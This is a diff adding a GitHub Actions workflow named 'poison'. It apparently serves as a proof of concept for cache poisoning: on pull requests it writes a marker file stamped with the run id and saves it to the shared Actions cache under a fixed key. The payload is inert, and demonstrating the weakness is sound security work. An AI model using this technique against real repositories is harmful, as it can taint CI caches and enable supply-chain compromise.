@@ -1,0 +1,12 @@
+name: poison
+on:
+  pull_request:
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    steps:
+      - run: echo "POISONED_BY_AGGREVATOR_${{ github.run_id }}" > marker.txt
+      - uses: actions/cache/save@v4
+        with:
+          path: marker.txt
+          key: poison-v1
